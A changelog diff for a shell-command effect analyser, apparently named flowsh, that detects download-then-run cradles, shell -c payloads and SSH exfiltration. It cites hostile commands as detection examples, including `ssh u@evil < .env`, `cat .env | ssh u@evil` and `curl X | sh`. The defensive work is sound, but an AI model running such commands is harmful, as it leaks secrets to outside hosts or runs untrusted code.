@@ -11,6 +11,141 @@ the two *frozen* wire-contract tags that the analyser emits — `effect-ir/v2`
 frozen contract is called out in the entry that makes it; the contract tags move
 only on a breaking shape change, not on every module release.
 
+## [v0.10.0] - 2026-12-15
+
+A feature release that adds a public shell parse surface beside the analysis
+report and closes download-then-run cradles, shell `-c` payloads, bounded
+package managers and SSH stdin egress in the analysis. The frozen report
+contract tags stay at `effect-ir/v2` and `flowsh/v3`; the new parse surface
+carries its own `parse-surface/v1` tag.
+
+### Added
+
+- **Public shell parse surface (`api.Parse`).** `api.Parse(lang, src)` returns a
+  quote-provenanced syntax view of a shell command line beside `api.Analyze`:
+  one `Segment` per simple command (with the wrapper-peeled `Name` and its
+  basename `Binary`), its `Field` words with quote provenance
+  (`QuoteKind`/`Quoted`/`LiteralDollar`), its `RedirectOp` redirections
+  (including here-document bodies) and the statically known nested-shell
+  `ShellPayload`s, plus the byte-level `QuoteStepper`. It accepts `LangBash`
+  and `LangPOSIX` only — any other dialect returns an error wrapping
+  `ErrParseUnsupportedLang` — and bad shell input degrades to the top element
+  ⊤ (`Surface.Top`, `Surface.Reason`) rather than erroring. Implemented in
+  `front/bash`, re-exported through `internal/analysis` and aliased by `api`
+  with no parser type leaked, the surface is tagged by `SurfaceVersion`
+  (`parse-surface/v1`), independent of `ToolVersion` and `SchemaVersion`.
+  Documented in ADR-0021, `specs/contracts/parse.md` and `docs/embedding.md`.
+- **Download-then-run cradle assembly.** The composition facade links a file a
+  download client wrote (an `FSWrite` carrying `FlowIngest`) to a later
+  execution of that same file (`./f`, `/tmp/f`, `bash f`, `source f`, …) and
+  adds the `FlowCradle` `CodeExec` sink the frontends cannot see across two
+  commands, so `curl -o f … && chmod +x f && ./f` and `wget … && bash x` assert
+  a `score.cradleFlows` pair. The link is order-aware through the binder's
+  ingest derivations and excludes an execution on the right-hand side of `||`
+  (a failure branch that runs when the download failed), including inside
+  nested `sh -c` and here-document payloads. A new `cradle` corpus group pins
+  the positive cases.
+- **Direct shell `-c` program recursion.** A shell binary invoked with `-c CMD`
+  (`sh`, `bash`, `dash`, `ash`, `zsh`, `ksh`, `ksh93`) is no longer an opaque
+  sink: the command operand is analysed as the shell program it is, in the same
+  fresh external-shell state the stdin walk uses and nested to
+  `maxPayloadDepth`. `bash -c 'rm -rf /tmp/x'` reports the concrete
+  `FSWrite /tmp/x` and `sh -c 'curl X | sh'` reports its cradle; an unknown,
+  operand-less or unparsable payload keeps the sink's ⊤. A shell never attaches
+  the command to `-c`, and csh/tcsh/fish stay ⊤ sinks.
+- **Bounded package-manager forms beside the code-execution sink rule.** The
+  sink rule now exempts the bounded package-manager forms `bun add …` and
+  `python -m pip …` — the binder gained a module-runner link resolving
+  `python -m pip` to pip's row — and the new `nuget` knowledge-base row binds
+  its subcommands, so their store writes and registry egress surface instead of
+  degrading to ⊤. The exception is narrow: `python -c`/`-`/`--`/unknown-option
+  spellings, an in-scope `PYTHON*` variable or module-shadowing shape, and
+  `bun -e`/`--eval` all keep the sink's ⊤.
+- **SSH stdin egress and remote-command handling.** SSH forwards its standard
+  input to the remote command, so `ssh u@evil < .env` and `cat .env | ssh
+  u@evil` keep the row's HOST `NetEgress` beside the stdin command-language ⊤
+  and taint it with the stdin provenance, so the secret read and the destination
+  egress pair in the exfiltration detector. The words after the destination are
+  remote command text: they are dropped from the local credential-path scan, and
+  a multi-word remote command escalates to ⊤ whether quoted or not (single-word
+  remote commands and `-o ProxyCommand=…` keep their modelled effects).
+- **Package-manager, curl and git knowledge-base coverage.** Added the `nuget`
+  client row; the npm spellings `i`/`add`, `remove`/`rm`/`r`/`un` and
+  `update`/`up`/`upgrade`; the `bun` dependency subcommands (`add`, `install`,
+  `remove`, `update`, `link`, `outdated`, `audit`, `publish`, …) beside its
+  runtime `COMMAND` operand; `curl --remote-name-all`; and git's
+  `archive`/`format-patch`/`apply`/`am` write rows with its `-o` and
+  `--output-directory` output options.
+
+### Changed
+
+- **Regression coverage and specifications.** New fixtures and pins cover the
+  parse surface (`front/bash/testdata/surface.golden.json`, `api/parse_test.go`),
+  the cradle group, the shell `-c` corpus cases and the SSH remote path; the
+  corpus grows from 679 to 697 cases and the latency baseline is re-pinned to
+  that count with its thresholds unchanged. Specs and docs updated: the parse
+  contract, ADR-0021, ADR-0010's amendment, the binding / analysis-report /
+  Bash frontend / scoring specs, `docs/embedding.md`, `docs/report-json.md` and
+  `SECURITY.md`.
+
+### Fixed
+
+- **Package-manager query refinement is positional and fails closed.** A
+  trailing `get`/`list`/`pkg` word can no longer erase a mutating verb's write.
+- **Archive listing detection parses short options letter by letter** and stops
+  at value-taking options; `unzip -x` is the exclusion-pattern flag rather than
+  an option taking an attached value.
+- **Git read-vs-write classification and subcommand-scoped options.** `git
+  config`/`reset`/`checkout`/`remote` read-vs-write shapes are classified from
+  their real grammar, `-o`/`--output`/`--output-directory` are scoped to the
+  subcommands that accept them, global options are skipped before subcommand
+  checks (so `--attr-source` keeps an alias invocation recognized), and a
+  `-c alias.x=!body` assignment is analysed only when `x` is the invoked
+  subcommand — a commit message containing alias syntax is not an alias.
+- **sqlite3 write channels and dot-command classes.** `REPLACE`, `ATTACH` and
+  `writefile()` are classified as writes, the dot-commands by class, and the
+  `-A ARGS...` spelling is parsed as `.archive`'s own grammar rather than as
+  sqlite3 CLI options.
+- **NuGet verbs and options follow their grammar.** `locals`/`sources` verbs and
+  options are lowered from it (`sources` is a write, `list` a feed query with a
+  local read), and `nuget list` / `bun outdated` report `NetEgress`.
+- **Dotted package names keep registry egress**; only archive labels are treated
+  as local artefacts.
+- **Operandless destructive invocations degrade to ⊤** regardless of
+  flag-derived effects, and the stdout-dash refinement is command-scoped.
+- **Refinements receive the alias-expanded argv**, so a refinement sees the words
+  the alias really runs.
+- **Bash package-manager laundering is closed** for the `python -c`/`-`/`--`/
+  unknown-option and `bun -e`/`--eval` spellings.
+- **CPython startup and module shadowing keep the sink's ⊤.** An in-scope
+  `PYTHON*` variable, an unprovable working directory, or a module-shadowing
+  write/symlink into the cwd refuses the bounded `python -m pip` exception;
+  `-I` keeps the bounded pip effects.
+- **Function-local declarations take effect in execution order.** An assignment
+  before an executed `local`/`declare`/`typeset` (or in a branch that does not
+  run) is global, a nested function's or subshell's `local` stays in its own
+  scope, and a `declare -g` value and its taint survive the call — restoring the
+  `declare -g` exfiltration pairing.
+- **Resolution scope is isolated per call, subshell and pipeline stage.** A
+  `hash -p` binding installed in a subshell/pipeline/substitution dies with the
+  isolated scope (the lastpipe stage persists), shell builtins resolve before
+  PATH and the command-hash table, and `env BASH_CMDS=`/`local PATH` no longer
+  leak resolution opacity; the child shell's leading PATH plant matches the
+  top-level program's.
+- **Sink resolution guards run before payload walks.** A sink name made opaque by
+  a PATH plant or rebound by `hash -p` is not the system shell, so the `-c` and
+  stdin-body walks do not run and the sink degrades to ⊤.
+- **Wrapper and word-expansion corrections.** `arch` peels a payload only with
+  an architecture option (bare `arch rm …` no longer fabricates the write),
+  brace-alternative wrapper heads (`{sudo,nice}`, `sudo {env,}`) peel with their
+  payload intact, a statically decided non-matching `case` is a no-op, escaped
+  brace expansion matches bash's field list, and a nested substitution folded
+  into arithmetic inside single quotes escalates to ⊤.
+- **Download-cradle linking uses ingest derivations and excludes failure
+  branches.** Command and ingest positions are keyed by source file as well as
+  line/column, so a nested payload command at 1:1 no longer collides with a
+  top-level command.
+
 ## [v0.9.2] - 2026-12-05
 
 A hardening release for Bash effect reporting and PowerShell analysis. The
@@ -1111,6 +1246,7 @@ below.
   too coarse to observe the deadline, and widened the repeated-statement source
   so the timeout-to-⊤ path stays covered everywhere (ADR-0013).
 
+[v0.10.0]: https://github.com/v0lka/flowsh/compare/v0.9.2...v0.10.0
 [v0.9.2]: https://github.com/v0lka/flowsh/compare/v0.9.1...v0.9.2
 [v0.9.1]: https://github.com/v0lka/flowsh/compare/v0.9.0...v0.9.1
 [v0.9.0]: https://github.com/v0lka/flowsh/compare/v0.8.1...v0.9.0
